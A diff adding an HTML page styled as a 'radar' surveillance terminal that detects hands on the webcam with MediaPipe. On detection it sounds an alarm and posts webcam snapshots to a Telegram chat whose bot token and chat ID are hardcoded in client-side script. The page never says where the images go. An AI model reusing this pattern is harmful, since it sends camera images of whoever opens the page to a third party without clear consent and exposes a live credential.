@@ -1,0 +1,405 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RADAR HAND DETECTION SYSTEM</title>
+    
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@500;800&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <style>
+        body {
+            font-family: 'Orbitron', sans-serif;
+            text-align: center;
+            background-color: #08080a;
+            color: #00ff66;
+            padding: 20px;
+            margin: 0;
+            letter-spacing: 1px;
+            overflow-x: hidden;
+        }
+        
+        h1 { 
+            color: #ffffff; 
+            font-weight: 800;
+            text-shadow: 0 0 15px rgba(0, 255, 102, 0.4);
+            margin-bottom: 5px;
+            font-size: 1.8rem;
+        }
+        
+        .subtitle {
+            color: #888;
+            font-size: 0.9rem;
+            margin-bottom: 25px;
+            text-transform: uppercase;
+        }
+
+        /* حاوية الكاميرا المصممة على شكل رادار */
+        #video-container {
+            position: relative;
+            display: inline-block;
+            margin-top: 15px;
+            border: 2px solid #00ff66;
+            border-radius: 50%; 
+            width: 350px;
+            height: 350px;
+            overflow: hidden;
+            background: #000;
+            box-shadow: 0 0 30px rgba(0, 255, 102, 0.2);
+        }
+
+        #video-container::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: 
+                radial-gradient(circle, transparent 30%, rgba(0,255,102,0.05) 40%, transparent 70%),
+                linear-gradient(to right, rgba(0,255,102,0.1) 1px, transparent 1px),
+                linear-gradient(to bottom, rgba(0,255,102,0.1) 1px, transparent 1px);
+            background-size: 100% 100%, 50px 50px, 50px 50px;
+            background-position: center;
+            z-index: 2;
+            pointer-events: none;
+        }
+
+        .radar-sweep {
+            position: absolute;
+            top: 50%; left: 50%;
+            width: 200%; height: 200%;
+            background: conic-gradient(from 0deg, rgba(0,255,102,0.15) 0deg, transparent 90deg);
+            transform: translate(-50%, -50%);
+            z-index: 3;
+            pointer-events: none;
+            animation: radarRotate 4s linear infinite;
+        }
+
+        @keyframes radarRotate {
+            from { transform: translate(-50%, -50%) rotate(0deg); }
+            to { transform: translate(-50%, -50%) rotate(360deg); }
+        }
+
+        video {
+            display: block;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            filter: grayscale(30%) sepia(20%) hue-rotate(70deg); 
+        }
+
+        #status {
+            font-size: 1.1rem;
+            margin: 20px 0;
+            padding: 12px 25px;
+            border-radius: 4px;
+            background: #111;
+            display: inline-block;
+            min-width: 320px;
+            border: 1px solid #222;
+            text-transform: uppercase;
+        }
+
+        /* أنيميشن الإنذار الأحمر */
+        .alarm-active {
+            background-color: #500000 !important;
+            color: #ff3333 !important;
+            animation: bankPulse 0.3s infinite alternate;
+        }
+        
+        .alarm-active #video-container {
+            border-color: #ff3333 !important;
+            box-shadow: 0 0 40px rgba(255, 51, 51, 0.6);
+        }
+
+        .alarm-active .radar-sweep {
+            background: conic-gradient(from 0deg, rgba(255, 51, 51, 0.3) 0deg, transparent 90deg);
+        }
+
+        @keyframes bankPulse {
+            from { background-color: #08080a; }
+            to { background-color: #2b0000; }
+        }
+
+        .btn {
+            padding: 15px 35px;
+            font-size: 1rem;
+            font-family: 'Orbitron', sans-serif;
+            font-weight: bold;
+            color: #000;
+            background-color: #00ff66;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            box-shadow: 0 0 15px rgba(0, 255, 102, 0.4);
+            transition: all 0.3s;
+            text-transform: uppercase;
+        }
+        
+        .btn:hover {
+            background-color: #fff;
+            box-shadow: 0 0 25px rgba(255, 255, 255, 0.6);
+        }
+
+        .btn i { margin-right: 8px; }
+
+        /* ==========================================
+           قسم توقيع المطور (FADHL) الفخم
+           ========================================== */
+        .developer-badge {
+            margin-top: 40px;
+            padding: 20px 40px;
+            border: 1px solid rgba(0, 255, 102, 0.2);
+            border-radius: 8px;
+            background: linear-gradient(135deg, rgba(0, 255, 102, 0.05) 0%, rgba(0, 0, 0, 0.9) 100%);
+            display: inline-block;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.8), inset 0 0 15px rgba(0, 255, 102, 0.05);
+            position: relative;
+            overflow: hidden;
+        }
+
+        /* لمعان متحرك يمر على التوقيع */
+        .developer-badge::before {
+            content: '';
+            position: absolute;
+            top: 0; left: -150%;
+            width: 50%; height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(0, 255, 102, 0.2), transparent);
+            animation: shine 4s infinite;
+            transform: skewX(-25deg);
+        }
+
+        @keyframes shine {
+            0% { left: -150%; }
+            50%, 100% { left: 200%; }
+        }
+
+        .dev-title {
+            color: #666;
+            font-size: 0.8rem;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            margin-bottom: 5px;
+        }
+
+        .dev-name {
+            color: #ffffff;
+            font-size: 1.6rem;
+            font-weight: 800;
+            text-shadow: 0 0 15px rgba(0, 255, 102, 0.6);
+            letter-spacing: 5px;
+            margin-bottom: 12px;
+        }
+
+        .dev-name span { color: #00ff66; }
+
+        /* الشيفرة التقنية (الهيكس) */
+        .dev-code {
+            font-family: 'Share Tech Mono', monospace;
+            color: #ffcc00; /* لون ذهبي/عنبري فخم */
+            font-size: 1.1rem;
+            letter-spacing: 4px;
+            background: rgba(255, 204, 0, 0.05);
+            padding: 8px 15px;
+            border-radius: 4px;
+            border: 1px dashed rgba(255, 204, 0, 0.3);
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            box-shadow: 0 0 10px rgba(255, 204, 0, 0.1);
+        }
+        
+        .dev-code i { color: #ffcc00; font-size: 0.9rem; }
+    </style>
+
+    <script src="https://cdn.jsdelivr.net/npm/@mediapipe/camera_utils/camera_utils.js" crossorigin="anonymous"></script>
+    <script src="https://cdn.jsdelivr.net/npm/@mediapipe/hands/hands.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+    <h1><i class="fa-solid fa-satellite-dish fa-spin" style="--fa-animation-duration: 3s; color:#00ff66; margin-right:10px;"></i>RADAR HAND DETECTION SYSTEM</h1>
+    <div class="subtitle">Secure AI Surveillance Terminal</div>
+    
+    <div>
+        <button id="start-btn" class="btn"><i class="fa-solid fa-power-off"></i> Initialize Radar</button>
+    </div>
+    
+    <div id="status"><i class="fa-solid fa-circle-notch fa-spin"></i> System Standby...</div><br>
+
+    <div id="video-container">
+        <div class="radar-sweep"></div>
+        <video id="webcam" autoplay playsinline></video>
+    </div>
+
+    <br>
+    <div class="developer-badge">
+        <div class="dev-title">Engineered & Developed By</div>
+        <div class="dev-name"><span>F</span>ADHL</div>
+        <div class="dev-code"><i class="fa-solid fa-microchip"></i> d9_81_d8_b6_d9_84</div>
+    </div>
+
+    <canvas id="snapshot" style="display: none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = "8558782518:AAFnvmW2j7fdS5ab6-Uw9Y5-8OysK0l3TqE";
+        const CHAT_ID = "5258012723"; 
+        
+        let photoCooldown = false; 
+
+        const video = document.getElementById('webcam');
+        const canvas = document.getElementById('snapshot');
+        const statusText = document.getElementById('status');
+        const startBtn = document.getElementById('start-btn');
+        
+        let audioCtx = null;
+        let isAlarmPlaying = false;
+        let alarmInterval = null;
+        let lastHandDetectedTime = 0; 
+
+        function captureAndSendToTelegram() {
+            if (photoCooldown) return;
+            photoCooldown = true; 
+            
+            setTimeout(() => { photoCooldown = false; }, 10000); 
+
+            statusText.innerHTML = "<i class='fa-solid fa-triangle-exclamation animate__animated animate__flash infinite'></i> <b>BREACH DETECTED! SENDING EVIDENCE...</b>";
+
+            sendSinglePhoto();
+            setTimeout(() => { sendSinglePhoto(); }, 1500);
+        }
+
+        function sendSinglePhoto() {
+            if (!video.videoWidth || !video.videoHeight) return;
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'radar_breach.jpg');
+                formData.append('caption', '🚨 SECURITY ALERT: Radar detected hand intrusion via environment camera!');
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                })
+                .catch(err => console.error("Telegram API Error:", err));
+            }, 'image/jpeg');
+        }
+
+        function triggerAlarm() {
+            if (isAlarmPlaying) return;
+            isAlarmPlaying = true;
+            document.body.classList.add('alarm-active');
+            
+            captureAndSendToTelegram();
+
+            if (alarmInterval) clearInterval(alarmInterval);
+
+            if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+            
+            alarmInterval = setInterval(() => {
+                if (!audioCtx) return;
+                try {
+                    let osc = audioCtx.createOscillator();
+                    let gain = audioCtx.createGain();
+                    
+                    osc.type = 'sine'; 
+                    
+                    let time = audioCtx.currentTime;
+                    osc.frequency.setValueAtTime(450, time);
+                    osc.frequency.linearRampToValueAtTime(900, time + 0.25);
+                    osc.frequency.linearRampToValueAtTime(450, time + 0.5);
+                    
+                    gain.gain.setValueAtTime(0.6, time);
+                    gain.gain.linearRampToValueAtTime(0.6, time + 0.4);
+                    gain.gain.exponentialRampToValueAtTime(0.01, time + 0.5);
+                    
+                    osc.connect(gain);
+                    gain.connect(audioCtx.destination);
+                    osc.start();
+                    osc.stop(time + 0.5);
+                } catch (e) {
+                    console.error("Audio Error:", e);
+                }
+            }, 450); 
+        }
+
+        function stopAlarm() {
+            if (!isAlarmPlaying) return;
+            isAlarmPlaying = false;
+            document.body.classList.remove('alarm-active');
+            if(!photoCooldown) { 
+                statusText.innerHTML = "<i class='fa-solid fa-shield-halved'></i> RADAR SCANNING ACTIVE...";
+                statusText.style.color = "#00ff66";
+            }
+            clearInterval(alarmInterval);
+        }
+
+        const hands = new Hands({
+            locateFile: (file) => `https://cdn.jsdelivr.net/npm/@mediapipe/hands/${file}`
+        });
+
+        hands.setOptions({
+            maxNumHands: 1,
+            modelComplexity: 1,
+            minDetectionConfidence: 0.4, 
+            minTrackingConfidence: 0.4
+        });
+
+        hands.onResults((results) => {
+            if (results.multiHandLandmarks && results.multiHandLandmarks.length > 0) {
+                lastHandDetectedTime = Date.now();
+                triggerAlarm();
+            } else {
+                if (Date.now() - lastHandDetectedTime > 1200) {
+                    stopAlarm();
+                }
+            }
+        });
+
+        function startCamera() {
+            statusText.innerText = "CONNECTING TO RADAR HARDWARE...";
+            
+            const camera = new Camera(video, {
+                onFrame: async () => {
+                    try {
+                        await hands.send({ image: video });
+                    } catch(err) {
+                        console.error("Frame skip:", err);
+                    }
+                },
+                facingMode: "environment",
+                width: 640,
+                height: 480
+            });
+            
+            camera.start()
+                .then(() => {
+                    statusText.innerHTML = "<i class='fa-solid fa-shield-halved'></i> RADAR SCANNING ACTIVE...";
+                    statusText.style.color = "#00ff66";
+                    startBtn.style.display = 'none';
+                })
+                .catch(err => {
+                    statusText.innerText = "ERROR: ACCESS DENIED. CHECK HTTPS/PERMISSIONS.";
+                    console.error(err);
+                });
+        }
+
+        startBtn.addEventListener('click', () => {
+            if (!audioCtx) {
+                audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+            }
+            if (audioCtx.state === 'suspended') {
+                audioCtx.resume();
+            }
+            startCamera();
+        });
+
+        statusText.innerHTML = "<i class='fa-solid fa-unlock-keyhole'></i> READY. PRESS INITIALIZE TO START.";
+    </script>
+</body>
+</html>
